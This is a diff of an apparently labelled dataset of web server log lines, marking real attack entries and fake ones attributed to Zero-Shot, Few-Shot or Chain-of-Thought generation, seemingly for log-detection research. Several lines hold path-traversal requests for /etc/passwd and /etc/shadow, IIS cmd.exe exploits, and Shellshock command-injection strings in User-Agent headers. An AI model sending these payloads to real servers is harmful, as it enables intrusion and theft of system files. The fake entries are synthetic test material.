@@ -19,24 +19,24 @@
 [Tue Jul 12 22:50:49 2005] [error] [client 221.221.159.103] File does not exist: /var/www/html/scripts/..\xc1\x9c.. | REAL | N/A
 [Sat Jul 16 22:59:42 2005] [error] [client 203.112.195.156] File does not exist: /var/www/html/scripts/root.exe | REAL | N/A
 [Sat Jul 16 23:01:01 2005] [error] [client 203.112.195.156] File does not exist: /var/www/html/scripts/..%2f.. | REAL | N/A
-203.0.113.15 - - [Fri Nov 04 15:48:10 2005] "GET /../../../../etc/passwd HTTP/1.1" 400 245 "-" "curl/7.81.0" | FAKE | Zero-Shot
-203.0.113.15 - - [Fri Nov 04 15:48:11 2005] "GET /%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd HTTP/1.1" 404 210 "-" "curl/7.81.0" | FAKE | Zero-Shot
-203.0.113.15 - - [Fri Nov 04 15:48:12 2005] "GET /..%5c..%5c/etc/passwd HTTP/1.1" 404 208 "-" "curl/7.81.0" | FAKE | Zero-Shot
-203.0.113.15 - - [Fri Nov 04 15:48:14 2005] "GET /cgi-bin/../../../../etc/passwd HTTP/1.1" 404 221 "-" "curl/7.81.0" | FAKE | Zero-Shot
-203.0.113.15 - - [Fri Nov 04 15:48:16 2005] "GET /cmd.exe?c+dir HTTP/1.1" 404 202 "-" "curl/7.81.0" | FAKE | Zero-Shot
-203.0.113.15 - - [Fri Nov 04 15:48:18 2005] "GET /scripts/..%255c../winnt/system32/cmd.exe?/c+dir HTTP/1.1" 404 218 "-" "curl/7.81.0" | FAKE | Zero-Shot
-203.0.113.15 - - [Fri Nov 04 15:48:28 2005] "GET /assets/..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd%00 HTTP/1.1" 400 215 "-" "curl/7.81.0" | FAKE | Zero-Shot
-203.0.113.88 - - [Mon Oct 10 13:56:17 2005] "GET /..%5c..%5c/etc/passwd HTTP/1.1" 400 312 "-" "python-requests/2.28.1" | FAKE | Few-Shot
-203.0.113.88 - - [Mon Oct 10 13:56:18 2005] "GET /../../../../../../../../etc/passwd HTTP/1.1" 400 312 "-" "python-requests/2.28.1" | FAKE | Few-Shot
-203.0.113.88 - - [Mon Oct 10 13:56:18 2005] "GET /images/..%5c..%5c/etc/passwd HTTP/1.1" 404 209 "-" "python-requests/2.28.1" | FAKE | Few-Shot
-203.0.113.88 - - [Mon Oct 10 13:56:19 2005] "GET /cgi-bin/cmd.exe?c+dir HTTP/1.1" 404 209 "-" "python-requests/2.28.1" | FAKE | Few-Shot
-203.0.113.88 - - [Mon Oct 10 13:56:19 2005] "GET /scripts/..%c0%af../winnt/system32/cmd.exe?c+dir HTTP/1.1" 404 209 "-" "python-requests/2.28.1" | FAKE | Few-Shot
-203.0.113.88 - - [Mon Oct 10 13:56:20 2005] "GET /index.php?page=../../../../../../../../etc/passwd HTTP/1.1" 200 2480 "-" "python-requests/2.28.1" | FAKE | Few-Shot
-203.0.113.88 - - [Mon Oct 10 13:56:21 2005] "GET /%2e%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd HTTP/1.1" 400 312 "-" "python-requests/2.28.1" | FAKE | Few-Shot
-203.0.113.45 - - [Fri Nov 04 15:31:02 2005] "GET /image.php?file=../../../../../../etc/passwd HTTP/1.1" 200 1205 "-" "python-requests/2.28.1" | FAKE | Chain-of-Thought
-203.0.113.45 - - [Fri Nov 04 15:31:03 2005] "GET /image.php?file=..%5c..%5c..%5c..%5cetc%5cpasswd HTTP/1.1" 200 1205 "-" "python-requests/2.28.1" | FAKE | Chain-of-Thought
-203.0.113.45 - - [Fri Nov 04 15:31:05 2005] "GET /image.php?file=../../../../../../etc/shadow HTTP/1.1" 403 218 "-" "python-requests/2.28.1" | FAKE | Chain-of-Thought
-203.0.113.45 - - [Fri Nov 04 15:31:22 2005] "GET /scripts/..%c0%af../winnt/system32/cmd.exe?c+dir HTTP/1.1" 404 209 "-" "python-requests/2.28.1" | FAKE | Chain-of-Thought
-203.0.113.45 - - [Fri Nov 04 15:31:23 2005] "GET /cgi-bin/status?cmd=id HTTP/1.1" 404 209 "-" "python-requests/2.28.1" | FAKE | Chain-of-Thought
-203.0.113.45 - - [Fri Nov 04 15:31:25 2005] "GET /cgi-bin/test.cgi HTTP/1.1" 200 342 "-" "() { :;}; /bin/bash -c 'echo vulnerable'" | FAKE | Chain-of-Thought
-203.0.113.45 - - [Fri Nov 04 15:31:35 2005] "GET /cgi-bin/test.cgi HTTP/1.1" 200 54 "-" "() { :;}; /bin/bash -c 'cat /etc/passwd'" | FAKE | Chain-of-Thought
+192.168.45.101 - - [Fri Nov 04 20:27:15 2005] "GET /..%5c..%5c..%5cetc/passwd HTTP/1.1" 404 1234 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36" | FAKE | Zero-Shot
+192.168.45.101 - - [Fri Nov 04 20:27:16 2005] "GET /..%2f..%2f..%2f..%2fetc/passwd HTTP/1.1" 403 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36" | FAKE | Zero-Shot
+192.168.45.101 - - [Fri Nov 04 20:27:17 2005] "GET /..%252f..%252f..%252f..%252fetc/passwd HTTP/1.1" 200 4096 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36" | FAKE | Zero-Shot
+192.168.45.101 - - [Fri Nov 04 20:27:18 2005] "GET /cmd.exe?c=dir HTTP/1.1" 200 256 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36" | FAKE | Zero-Shot
+192.168.45.101 - - [Fri Nov 04 20:27:20 2005] "GET /..%5c..%5c..%5cwindows/system32/cmd.exe HTTP/1.1" 404 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36" | FAKE | Zero-Shot
+192.168.45.101 - - [Fri Nov 04 20:27:22 2005] "GET /cgi-bin/../../../etc/passwd HTTP/1.1" 404 128 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36" | FAKE | Zero-Shot
+192.168.45.101 - - [Fri Nov 04 20:27:25 2005] "GET /..%2f..%2f..%2f..%2fboot.ini HTTP/1.1" 404 64 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36" | FAKE | Zero-Shot
+10.147.22.89 - - [Fri Nov 04 14:23:12 2005] "GET /..%2f..%2f..%2fetc/passwd HTTP/1.1" 403 892 "-" "curl/7.68.0" | FAKE | Few-Shot
+10.147.22.89 - - [Fri Nov 04 14:23:13 2005] "GET /..%5c..%5c..%5cwindows/system32/cmd.exe HTTP/1.1" 403 901 "-" "curl/7.68.0" | FAKE | Few-Shot
+10.147.22.89 - - [Fri Nov 04 14:23:14 2005] "GET /cmd.exe?c+dir HTTP/1.1" 404 512 "-" "python-requests/2.25.1" | FAKE | Few-Shot
+10.147.22.89 - - [Fri Nov 04 14:23:16 2005] "GET /cgi-bin/../../../etc/passwd HTTP/1.1" 403 892 "-" "curl/7.68.0" | FAKE | Few-Shot
+10.147.22.89 - - [Fri Nov 04 14:23:20 2005] "GET /..%2f..%2f..%2f..%2fboot.ini HTTP/1.1" 403 892 "-" "curl/7.68.0" | FAKE | Few-Shot
+10.147.22.89 - - [Fri Nov 04 14:23:22 2005] "GET /admin/../../etc/shadow HTTP/1.1" 403 892 "-" "curl/7.68.0" | FAKE | Few-Shot
+10.147.22.89 - - [Fri Nov 04 14:23:26 2005] "GET /..%252f..%252fetc/passwd HTTP/1.1" 403 892 "-" "curl/7.68.0" | FAKE | Few-Shot
+203.0.113.45 - - [Fri Nov 04 20:31:18 2005] "GET /..%2f..%2f..%2fetc%2fpasswd HTTP/1.1" 400 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/108.0.0.0 Safari/537.36" | FAKE | Chain-of-Thought
+203.0.113.45 - - [Fri Nov 04 20:31:33 2005] "GET /..%5c..%5c..%5cwindows%5cwin.ini HTTP/1.1" 400 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/108.0.0.0 Safari/537.36" | FAKE | Chain-of-Thought
+203.0.113.45 - - [Fri Nov 04 20:31:48 2005] "GET /..%252f..%252f..%252fetc%252fpasswd HTTP/1.1" 400 512 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/108.0.0.0 Safari/537.36" | FAKE | Chain-of-Thought
+203.0.113.45 - - [Fri Nov 04 20:32:05 2005] "GET /cmd.exe?c+dir HTTP/1.1" 404 623 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/108.0.0.0 Safari/537.36" | FAKE | Chain-of-Thought
+203.0.113.45 - - [Fri Nov 04 20:32:21 2005] "GET /?/cmd.exe HTTP/1.1" 404 623 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/108.0.0.0 Safari/537.36" | FAKE | Chain-of-Thought
+203.0.113.45 - - [Fri Nov 04 20:33:08 2005] "GET /cgi-bin/test.cgi HTTP/1.1" 404 623 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/108.0.0.0 Safari/537.36" | FAKE | Chain-of-Thought
+203.0.113.45 - - [Fri Nov 04 20:34:08 2005] "GET /..%2f..%2f..%2f..%2fboot.ini HTTP/1.1" 403 1245 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/108.0.0.0 Safari/537.36" | FAKE | Chain-of-Thought
